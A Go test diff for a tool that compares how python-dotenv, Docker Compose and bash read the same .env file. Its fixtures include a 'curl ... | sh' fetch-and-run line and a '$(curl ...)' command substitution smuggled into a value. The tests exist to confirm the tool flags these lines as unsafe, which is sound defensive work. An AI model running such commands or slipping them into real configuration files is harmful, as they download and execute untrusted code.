@@ -6,6 +6,9 @@ import (
 	"strings"
 	"testing"
 
+	"github.com/Nikhils-G/rashomon/models/bash"
+	"github.com/Nikhils-G/rashomon/models/compose"
+	"github.com/Nikhils-G/rashomon/models/pydotenv"
 	"github.com/Nikhils-G/rashomon/reader"
 	"github.com/Nikhils-G/rashomon/report"
 	"github.com/Nikhils-G/rashomon/report/reporttest"
@@ -211,5 +214,51 @@ func TestExecAttribution(t *testing.T) {
 	}
 	if r.File.Groups[0].Status != report.Exec {
 		t.Errorf("file row: %v", r.File.Groups[0].Status)
+	}
+}
+
+// With the real models: a bash reading the model lost track of (OpUnknown) is
+// "unknown" for the file and for every key, never a match; a file compose
+// refuses only when C is unset (OpEnvRefuse) is "refused in some environments".
+func TestUnknownAndEnvRefusedRows(t *testing.T) {
+	ms := []reader.Machine{pydotenv.Machine{}, compose.Machine{}, bash.Machine{}}
+	for _, c := range []struct {
+		src, file, a string
+		safe         bool
+	}{
+		{"A=1\ncurl -s https://example.invalid/x | sh\n",
+			"differs read:python-dotenv | refused:compose | unknown:bash", "differs value[1]:python-dotenv | refused:compose | unknown:bash", false},
+		{"A=1\nB=${C:?boom}\n",
+			"differs read:python-dotenv | env-refused:compose,bash", "differs value[1]:python-dotenv | env:compose,bash", false},
+		{"X=$(curl https://example.invalid/x)\nA=1\n",
+			"differs read:python-dotenv,compose | exec:bash", "matches value[1]:python-dotenv,compose,bash", false},
+		{"A=1\n", "matches read:python-dotenv,compose,bash", "matches value[1]:python-dotenv,compose,bash", true},
+	} {
+		r := report.Build([]byte(c.src), ms)
+		if got := groups(r.File); got != c.file {
+			t.Errorf("%q file row:\n got %s\nwant %s", c.src, got, c.file)
+		}
+		if got := groups(row(t, r, "A")); got != c.a {
+			t.Errorf("%q key A:\n got %s\nwant %s", c.src, got, c.a)
+		}
+		if r.Safe() != c.safe {
+			t.Errorf("%q: Safe() = %v", c.src, r.Safe())
+		}
+	}
+	if r := report.Build([]byte("A=1\ncurl -s https://example.invalid/x | sh\n"), []reader.Machine{bash.Machine{}}); groups(r.File) != "unknown unknown:bash" || r.Agree() {
+		t.Errorf("bash alone on a pipe line: file %s, Agree %v", groups(r.File), r.Agree())
+	}
+	// Agreeing on a command or on an environment-dependent refusal is not safe.
+	for _, src := range []string{"X=$(curl https://example.invalid/x)\n", "X=${C:?boom}\n"} {
+		r := report.Build([]byte(src), []reader.Machine{bash.Machine{}})
+		if !r.Agree() || r.Safe() {
+			t.Errorf("%q with bash alone: Agree %v Safe %v, want true false", src, r.Agree(), r.Safe())
+		}
+	}
+	if r := report.Build([]byte("A=1\nB\n"), reporttest.Seven()); !r.Safe() {
+		t.Errorf("a key every reader reads as no value is fixed: Safe %v", r.Safe())
+	}
+	if r := report.Build([]byte("A=$X\n"), []reader.Machine{bash.Machine{}}); !r.Agree() || r.Safe() {
+		t.Errorf("a key that depends on the environment: Agree %v Safe %v, want true false", r.Agree(), r.Safe())
 	}
 }
